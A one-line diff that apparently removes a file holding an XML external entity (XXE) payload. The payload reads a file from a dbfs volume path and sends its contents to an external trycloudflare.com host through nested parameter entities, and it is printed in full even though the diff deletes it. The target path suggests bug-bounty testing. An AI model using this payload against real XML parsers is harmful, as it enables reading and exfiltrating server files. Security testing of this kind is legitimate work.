@@ -1,1 +1,0 @@
-<!ENTITY % f SYSTEM "dbfs:/Volumes/vrp_h1_prod/default/f250d_a9f460/own.txt"><!ENTITY % e "<!ENTITY &#37; s SYSTEM 'https://platforms-kelkoo-chassis-pixel.trycloudflare.com/xgot?d=%f;'>">%e;%s;
